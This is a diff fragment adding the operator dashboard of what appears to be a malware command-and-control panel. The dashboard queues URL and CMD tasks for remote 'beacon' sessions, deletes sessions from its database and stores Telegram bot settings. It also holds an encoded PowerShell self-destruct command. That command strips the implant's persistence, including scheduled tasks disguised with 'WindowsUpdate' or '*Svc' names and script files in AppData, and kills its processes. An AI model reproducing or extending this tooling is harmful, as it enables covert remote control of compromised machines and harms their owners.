+      document.body.appendChild(lb);
+      lb.querySelector('#lb-close').onclick = () => lb.remove();
+      lb.addEventListener('click', e => { if (e.target === lb) lb.remove(); });
+    }
+
+    // ── Task queue: load & delete ──────────────────────────
+    async function bcLoadTasks(uuid) {
+      if (!uuid) return;
+      try {
+        const r = await fetch('/api/beacon/tasks?uuid=' + encodeURIComponent(uuid));
+        const d = await r.json();
+        const all = d.tasks || [];
+        const pending = all.filter(t => !t.delivered);
+        document.getElementById('bc-tasks').textContent = pending.length;
+        const list = document.getElementById('bc-pending-list');
+        if (!pending.length) {
+          list.innerHTML = '<span style="color:var(--text-3);font-size:11px">No pending tasks.</span>';
+          return;
+        }
+        list.innerHTML = '';
+        pending.forEach(t => {
+          const row = document.createElement('div');
+          row.style.cssText = 'display:flex;align-items:center;gap:8px;padding:6px 8px;background:rgba(255,255,255,0.03);border:1px solid rgba(255,255,255,0.06);border-radius:6px;margin-bottom:5px;font-size:11px';
+          const col = t.type === 'URL' ? '#60a5fa' : t.type === 'CMD' ? '#f87171' : '#fbbf24';
+          const content = t.content.length > 38 ? t.content.substring(0, 38) + '…' : t.content;
+          row.innerHTML = `
+        <span style="padding:2px 7px;border-radius:4px;font-size:9.5px;font-weight:800;background:rgba(0,0,0,0.4);color:${col};flex-shrink:0">${t.type}</span>
+        <span style="flex:1;color:var(--text-2);overflow:hidden;text-overflow:ellipsis;white-space:nowrap" title="${bcEsc(t.content)}">${bcEsc(content)}</span>
+        <button onclick="bcDeleteTask(${t.id})" title="Delete task" style="width:22px;height:22px;border-radius:5px;border:1px solid rgba(239,68,68,0.25);background:rgba(239,68,68,0.07);color:#f87171;cursor:pointer;flex-shrink:0;display:grid;place-items:center;font-size:11px"><i class="fas fa-xmark"></i></button>
+      `;
+          list.appendChild(row);
+        });
+      } catch (e) { }
+    }
+
+    async function bcDeleteTask(id) {
+      try {
+        const r = await fetch('/api/beacon/task/delete', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ id }) });
+        const d = await r.json();
+        if (d.success) { bcLog('🗑 Task #' + id + ' deleted', 'warn'); bcLoadTasks(bcSelUuid); }
+        else { bcLog('❌ Delete error: ' + d.error, 'err'); }
+      } catch (e) { bcLog('❌ Network error', 'err'); }
+    }
+
+    // ── Session delete (dashboard + DB wipe) ──────────────
+    async function executeDelete(uuid, silent = false) {
+      if (uuid === bcSelUuid) {
+        bcSelUuid = null;
+        document.getElementById('bc-task-form').classList.add('hidden');
+        document.getElementById('bc-placeholder').classList.remove('hidden');
+        clearInterval(bcTaskPollId);
+      }
+      bcSessions = bcSessions.filter(x => x.uuid !== uuid);
+      bcRenderSessions();
+      if (!silent) bcLog('🗑 Session wiped from DB.', 'warn');
+      try { await fetch('/api/beacon/session/delete?uuid=' + encodeURIComponent(uuid)); } catch (e) {}
+    }
+
+    function showDeleteDbModal(uuid, hostname) {
+      const overlay = document.createElement('div');
+      overlay.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,0.65);backdrop-filter:blur(5px);z-index:9999;display:flex;align-items:center;justify-content:center;';
+      overlay.innerHTML = `
+        <div id="del-modal-panel" style="background:var(--panel);border:1px solid rgba(239,68,68,0.3);padding:30px 28px;border-radius:16px;text-align:center;max-width:360px;width:90%;box-shadow:0 12px 48px rgba(0,0,0,0.6);">
+          <i class="fas fa-trash-can" style="font-size:38px;color:#f87171;margin-bottom:14px;"></i>
+          <h2 style="color:var(--text);font-size:16px;margin:0 0 8px">Remove from Dashboard</h2>
+          <p style="color:var(--text-3);font-size:12px;margin:0 0 6px;">Remove <b style="color:var(--text);">${hostname}</b> from the dashboard & database?</p>
+          <p style="color:#f59e0b;font-size:11px;margin:0 0 22px;"><i class="fas fa-circle-exclamation"></i> If the beacon is still running it will reappear on next check-in. Use <b>Terminate &amp; Uninstall</b> to permanently kill it.</p>
+          <div style="display:flex;gap:10px;justify-content:center;">
+            <button id="del-cancel-btn" style="padding:10px 18px;border-radius:8px;background:var(--surface2);border:1px solid var(--border);color:var(--text);cursor:pointer;font-weight:700;font-size:13px;">Cancel</button>
+            <button id="del-confirm-btn" style="padding:10px 18px;border-radius:8px;background:#ef4444;border:none;color:#fff;cursor:pointer;font-weight:700;font-size:13px;"><i class="fas fa-trash-can"></i> Remove</button>
+          </div>
+        </div>`;
+      document.body.appendChild(overlay);
+
+      overlay.querySelector('#del-cancel-btn').onclick = () => overlay.remove();
+      overlay.querySelector('#del-confirm-btn').onclick = () => {
+        overlay.querySelector('#del-modal-panel').innerHTML = `
+          <i class="fas fa-trash-can" style="font-size:38px;color:#ef4444;margin-bottom:14px;animation:pulse-s 0.5s infinite;"></i>
+          <h2 style="color:var(--text);font-size:16px;margin:0 0 8px;">Wiping session...</h2>
+          <p style="color:var(--text-3);font-size:12px;margin:0;">Removing <b style="color:var(--text);">${hostname}</b> from the database.</p>`;
+        setTimeout(async () => {
+          await executeDelete(uuid);
+          overlay.remove();
+        }, 900);
+      };
+    }
+
+    // Legacy alias (used by inline row buttons via onclick)
+    function bcDeleteSession(uuid, hostname) { showDeleteDbModal(uuid, hostname); }
+
+    // ── Terminate & Uninstall (sends self-destruct CMD then removes session) ─
+    const KILL_CMD = btoa(unescape(encodeURIComponent(
+      'try{Get-ScheduledTask -EA SilentlyContinue|Where-Object{$_.TaskName -match "([A-Za-z]{8}Svc$|WindowsUpdate)"}|Unregister-ScheduledTask -Confirm:$false -EA SilentlyContinue}catch{};' +
+      'try{schtasks /query /fo csv | ConvertFrom-Csv | Where-Object { $_.TaskName -match "([A-Za-z]{8}Svc$|WindowsUpdate)" } | ForEach-Object { schtasks /delete /tn $_.TaskName /f }}catch{};' +
+      'try{Remove-Item -Path "$env:APPDATA\\Microsoft\\*.vbs", "$env:APPDATA\\Microsoft\\*.jse", "$env:APPDATA\\Microsoft\\*.lnk" -Force -Recurse -EA SilentlyContinue}catch{};' +
+      'try{$w=Get-WmiObject Win32_Process|Where-Object{$_.Name -match "wscript|cscript" -or ($_.CommandLine -match "powershell|-EncodedCommand" -and $_.ProcessId -ne $PID)};if($w){$w|ForEach-Object{Stop-Process -Id $_.ProcessId -Force -EA SilentlyContinue}}}catch{};' +
+      'Stop-Process -Id $PID -Force'
+    )));
+
+    document.getElementById('bc-terminate').addEventListener('click', async () => {
+      if (!bcSelUuid) return;
+      const s = bcSessions.find(x => x.uuid === bcSelUuid);
+      const host = s ? s.hostname : bcSelUuid;
+
+      const overlay = document.createElement('div');
+      overlay.innerHTML = `
+    <div style="position:fixed;inset:0;background:rgba(0,0,0,0.6);backdrop-filter:blur(4px);z-index:9999;display:flex;align-items:center;justify-content:center;">
+       <div class="term-modal-panel" style="background:var(--panel);border:1px solid rgba(239,68,68,0.3);padding:30px;border-radius:16px;text-align:center;max-width:350px;box-shadow:0 10px 40px rgba(0,0,0,0.5);">
+          <i class="fas fa-biohazard" style="font-size:48px;color:#ef4444;margin-bottom:15px;animation:pulse-s 1.5s infinite"></i>
+          <h2 style="color:var(--text);font-size:16px;margin-bottom:8px">Terminate Session</h2>
+          <p style="color:var(--text-3);font-size:12px;margin-bottom:20px;">Send self-destruct command to <b>${host}</b>?<br>This action cannot be undone.</p>
+          <div style="display:flex;gap:10px;justify-content:center;">
+             <button id="modal-cancel" style="padding:10px 16px;border-radius:8px;background:var(--surface2);border:1px solid var(--border);color:var(--text);cursor:pointer;font-weight:bold;">Cancel</button>
+             <button id="modal-kill" style="padding:10px 16px;border-radius:8px;background:#ef4444;border:none;color:#fff;cursor:pointer;font-weight:bold;">Initiate Kill</button>
+          </div>
+       </div>
+    </div>
+  `;
+      document.body.appendChild(overlay);
+
+      document.getElementById('modal-cancel').onclick = () => overlay.remove();
+      document.getElementById('modal-kill').onclick = async () => {
+        overlay.querySelector('.term-modal-panel').innerHTML = `
+          <i class="fas fa-biohazard" style="font-size:48px;color:#ef4444;margin-bottom:15px;animation:pulse-s 0.5s infinite"></i>
+          <h2 style="color:var(--text);font-size:16px;margin-bottom:8px">Terminate Session</h2>
+          <p style="color:var(--text-3);font-size:12px;margin-bottom:20px;">Transmitting to <b>${host}</b>...</p>
+        `;
+        try {
+          const r = await fetch('/api/beacon/task', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ uuid: bcSelUuid, task_type: 'CMD', content: KILL_CMD }) });
+          const d = await r.json();
+          if (d.success) {
+            bcLog('💀 Terminate queued for ' + host + ' — will execute on next check-in', 'err');
+            setTimeout(() => executeDelete(bcSelUuid, true), 30000);
+            bcLoadTasks(bcSelUuid);
+            overlay.querySelector('.term-modal-panel').innerHTML = `
+              <i class="fas fa-biohazard" style="font-size:48px;color:#ef4444;margin-bottom:15px;animation:pulse-s 1.5s infinite"></i>
+              <h2 style="color:var(--text);font-size:16px;margin-bottom:8px">Termination Queued</h2>
+              <p style="color:var(--text-3);font-size:12px;margin-bottom:20px;">The <span style="font-family:monospace;color:#ef4444;">KILL_CMD</span> has been dispatched to <b>${host}</b>.<br>It will self-destruct on its next check-in.</p>
+            `;
+            setTimeout(() => overlay.remove(), 5000);
+          } else {
+            overlay.querySelector('.term-modal-panel').innerHTML = `<h2 style="color:#ef4444;font-size:16px;margin-bottom:8px">Error</h2><p style="color:var(--text-3);font-size:12px;">${d.error}</p>`;
+            setTimeout(() => overlay.remove(), 2500);
+          }
+        } catch (e) {
+          overlay.querySelector('.term-modal-panel').innerHTML = `<h2 style="color:#ef4444;font-size:16px;margin-bottom:8px">Network Error</h2>`;
+          setTimeout(() => overlay.remove(), 2500);
+        }
+      };
+    });
+
+    // Settings JS
+    document.getElementById('settings-toggle-btn').addEventListener('click', async () => {
+      const d = document.getElementById('settings-dropdown');
+      d.style.display = d.style.display === 'none' ? 'block' : 'none';
+      if (d.style.display === 'block') {
+        try {
+          const r = await fetch('/api/config');
+          const j = await r.json();
+          document.getElementById('cfg-tg-bot').value = j.bot_token || '';
+          document.getElementById('cfg-tg-chat').value = j.chat_id || '';
+        } catch (e) { }
+      }
+    });
+    document.getElementById('cfg-save-btn').addEventListener('click', async () => {
+      const btn = document.getElementById('cfg-save-btn');
+      const oldTxt = btn.innerHTML;
+      btn.textContent = 'Saving...';
+      try {
+        await fetch('/api/config', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            bot_token: document.getElementById('cfg-tg-bot').value,
+            chat_id: document.getElementById('cfg-tg-chat').value
+          })
+        });
+        btn.textContent = 'Saved!';
+        setTimeout(() => { btn.innerHTML = oldTxt; document.getElementById('settings-dropdown').style.display = 'none'; }, 1000);
+      } catch (e) {
+        btn.textContent = 'Error!';
+        setTimeout(() => btn.innerHTML = oldTxt, 1500);
+      }
+    });
+
+    document.getElementById('bc-delete-session').addEventListener('click', () => {
+      if (!bcSelUuid) return;
+      const s = bcSessions.find(x => x.uuid === bcSelUuid);
+      showDeleteDbModal(bcSelUuid, s ? s.hostname : bcSelUuid);
+    });
+
+    // Poll sessions every 3s; restore log on page load
+    bcRestoreLogs();
+    bcPollSessions();
+    setInterval(bcPollSessions, 3000);
+  </script>
+</body>
+
+</html>
